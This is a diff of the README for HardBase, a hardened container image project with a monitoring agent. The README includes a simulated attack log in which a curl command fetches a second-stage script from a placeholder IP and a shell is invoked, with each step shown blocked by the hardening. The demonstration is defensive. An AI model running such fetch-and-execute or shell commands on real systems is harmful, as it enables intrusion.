@@ -1,16 +1,96 @@
-# HardBase
+<div align="center">
+
+<picture>
+  <source media="(prefers-color-scheme: dark)" srcset="docs/assets/hero-dark.png">
+  <img alt="HardBase — containers with nothing for an attacker to use" src="docs/assets/hero-light.png" width="860">
+</picture>
+
+<br>
+
+**Minimal, hardened container images with built-in security monitoring.**
+Build nginx, PostgreSQL, Redis or your own app into images that have no shell, no package
+manager and nothing an attacker can pivot through — then watch every container from one agent
+that reports to your SIEM.
+
+[![images](https://github.com/sixbyte/HardBase/actions/workflows/images.yml/badge.svg)](https://github.com/sixbyte/HardBase/actions/workflows/images.yml)
+[![daily scan](https://github.com/sixbyte/HardBase/actions/workflows/scan.yml/badge.svg)](https://github.com/sixbyte/HardBase/actions/workflows/scan.yml)
+![hardening: build-enforced](https://img.shields.io/badge/hardening-build--enforced-16a34a)
+![runtime: read--only · non--root · cap--drop ALL](https://img.shields.io/badge/runtime-read--only%20%C2%B7%20non--root%20%C2%B7%20cap--drop%20ALL-0ea5e9)
+![monitoring: syslog · SIEM](https://img.shields.io/badge/monitoring-syslog%20%C2%B7%20SIEM-f97316)
 
 [日本語](README.ja.md) · For AI coding agents: [AGENTS.md](AGENTS.md)
 
-A template repository for building **minimal, hardened container images** for Docker and Kubernetes, with built-in **security monitoring** that sends detections and container start/stop logs to syslog or your SIEM.
+</div>
 
-- **Minimal OS images**: `base-static` (~1 MB) and `base-glibc` (~23 MB). No shell, no package manager, no coreutils, non-root by default.
-- **Hardening enforced at build time**: every service image goes through `harden-check.sh`. The build fails if the image contains a shell, a package manager, setuid files, world-writable paths or executables you did not allow.
-- **Hardening enforced at run time**: read-only root, all capabilities dropped, `no-new-privileges`, resource limits.
-- **Service policies**: a `policy.yaml` per service lists what it may execute, write, listen on and connect to. It fails the build on unexpected executables and becomes Falco rules that report anything else, such as an nginx that suddenly connects out.
-- **One-command security status**: `make status` lists the hardening, allowed processes, writable paths, network reachability and detection rules of every container.
-- **sentinel**: a monitoring agent that reports container start/stop, `exec` into containers, hardening violations and (optionally) Falco kernel-level detections to stdout, syslog (RFC 5424) and SIEM webhooks.
-- **Ready-made services**: nginx, PostgreSQL, Redis and a sample web app, enabled by uncommenting a block in `compose.yaml`.
+---
+
+## Why HardBase
+
+Most container breaches don't end at the first bug. The attacker lands in a container and
+then reaches for the tools already sitting in the image — a shell, `curl`, a package manager,
+a writable filesystem — to pull a second stage, move sideways and dig in. **HardBase removes
+those tools and watches for the attempt.**
+
+- **Nothing to pivot through.** Images are built from Debian packages copied into `scratch`:
+  no shell, no package manager, no `curl`/`wget`, no coreutils, non-root by default. The
+  hardened `nginx` image ships **1** executable; the official `nginx` image ships **450**.
+- **Hardening enforced at build time.** Every image passes `harden-check.sh` or the build
+  fails. It rejects a shell, a package manager, setuid files, world-writable paths or any
+  executable you did not list in `policy.yaml`.
+- **Hardening enforced at run time.** Read-only root, all capabilities dropped,
+  `no-new-privileges`, `noexec` tmpfs, resource limits, data tier on an internet-less network.
+- **A policy per service.** One `policy.yaml` declares what a service may execute, write,
+  listen on and connect to. The same file fails the build on surprises and becomes Falco
+  rules that report anything outside it — an nginx that suddenly dials out, a write where
+  there should be none.
+- **One monitoring agent → your SIEM.** `sentinel` reports container start/stop, `exec` into
+  containers, hardening violations and (optionally) Falco kernel-level detections to stdout,
+  syslog (RFC 5424) and SIEM webhooks.
+- **One command to see your posture.** `make status` prints, for every container, how it is
+  hardened, what it may do and what gets reported.
+
+| | Official `nginx:1.29` | `hardbase/nginx` |
+| --- | --- | --- |
+| Image size | ~162 MB | **~42 MB** |
+| Executable files | 450 | **1** (`/usr/sbin/nginx`) |
+| setuid / setgid files | 11 | **0** |
+| Shell / package manager | yes | **none** |
+| Fixable HIGH/CRITICAL CVEs (Trivy) | many | **0** |
+| Root filesystem at runtime | writable | **read-only** |
+
+<sub>Measured in this repository on 2026-12-25 (`docker create` + `docker export`, Trivy 0.77 with `--ignore-unfixed`). Reproduce with `make scan` and `make example-status`.</sub>
+
+## See it stop an attack
+
+We ran a deliberately vulnerable service **on a HardBase-hardened container** and simulated
+what an attacker's payload does after a buffer-overflow RCE: fetch a second stage with `curl`,
+and drop + run a script with `echo`. Every step was blocked by the hardening, and the attempts
+are reported by the monitor.
+
+<div align="center">
+<img alt="An RCE payload is blocked at every step inside a HardBase container" src="docs/assets/detection-proof.png" width="820">
+</div>
+
+```text
+[BLOCKED] exec curl http://203.0.113.7/x.sh -> exec: "curl": executable file not found in $PATH
+[BLOCKED] exec /bin/sh -c 'id'              -> fork/exec /bin/sh: no such file or directory
+[BLOCKED] write code to /app/x.sh           -> open /app/x.sh: read-only file system
+[BLOCKED] write code to /etc/x.sh           -> open /etc/x.sh: read-only file system
+[RAN]     write code to /tmp/x.sh           -> ok          # /tmp is the one writable path…
+[BLOCKED] exec /tmp/x.sh                     -> fork/exec /tmp/x.sh: permission denied   # …but /tmp is noexec
+```
+
+No second stage, no shell, nothing persisted, nothing executed. On top of that, the monitor
+reports the activity — here is a real `sentinel` event for an `exec` attempt into the container:
+
+```json
+{"type":"detection.container_exec","severity":"high","source":"docker","rule":"exec-into-container",
+ "message":"Unexpected exec into a HardBase container: vuln-demo","process":{"cmdline":"/bin/sh "}}
+```
+
+The full walkthrough, every captured log, the Falco rules that catch the *in-container*
+attempts, and an honest note on what needs a real eBPF-capable host, are in
+**[docs/detection-demo.md](docs/detection-demo.md)**.
 
 ## Quick start
 
@@ -18,7 +98,8 @@ A template repository for building **minimal, hardened container images** for Do
 docker compose up -d
 ```
 
-This builds the minimal OS images and starts sentinel. No application runs yet: the repository top is the OS layer only.
+This builds the minimal OS images and starts `sentinel`. No application runs yet: the
+repository top is the OS layer only.
 
 To try a complete stack (nginx → web app → PostgreSQL / Redis):
 
@@ -28,6 +109,10 @@ docker compose up -d
 curl http://127.0.0.1:8080/        # static page served by nginx
 curl http://127.0.0.1:8080/app/    # proxied to the sample web app
 ```
+
+Requirements: Linux, Docker Engine 24+ with Compose v2.24+, `make`, `curl`. Falco (optional,
+for kernel-level detections) also needs a kernel with eBPF/BTF (5.8+) and permission to run a
+privileged container.
 
 ## How it works
 
@@ -99,6 +184,7 @@ sequenceDiagram
 | `templates/` | Dockerfile templates for your own services |
 | `examples/full-stack/` | A complete stack with every service enabled, plus the log output test |
 | `policies/` | Policy format and samples, Falco rules for HardBase; seccomp and workload profiles (planned) |
+| `docs/` | The detection demonstration and its captured logs |
 | `.github/workflows/` | CI, weekly rebuild, daily vulnerability scan |
 
 ## Adding nginx, PostgreSQL and Redis
@@ -108,9 +194,9 @@ Open `compose.yaml` and uncomment the block of each service you want. Each block
 | Service | Uncomment | Image size |
 | --- | --- | --- |
 | nginx | `nginx`, network `frontend` | ~42 MB |
-| Sample web app | `web`, networks `frontend` and `backend` | ~22 MB |
-| PostgreSQL 17 | `db`, `db-init`, `secrets-init`, network `backend`, volumes `db-data`, `db-secrets`, `redis-secrets` | ~130 MB (official image: ~670 MB) |
-| Redis 8 | `redis`, `secrets-init`, network `backend`, volumes `redis-data`, `redis-secrets`, `db-secrets` | ~79 MB |
+| Sample web app | `web`, networks `frontend` and `backend` | ~23 MB |
+| PostgreSQL 17 | `db`, `db-init`, `secrets-init`, network `backend`, volumes `db-data`, `db-secrets`, `redis-secrets` | ~113 MB (official image: ~670 MB) |
+| Redis 8 | `redis`, `secrets-init`, network `backend`, volumes `redis-data`, `redis-secrets`, `db-secrets` | ~63 MB |
 
 Then run `docker compose up -d` again. Passwords for PostgreSQL and Redis are generated on first start and stored in per-service volumes. The distroless database image has no shell, so `initdb` runs once in a short-lived `db-init` container based on the official image. Only the hardened image keeps running.
 
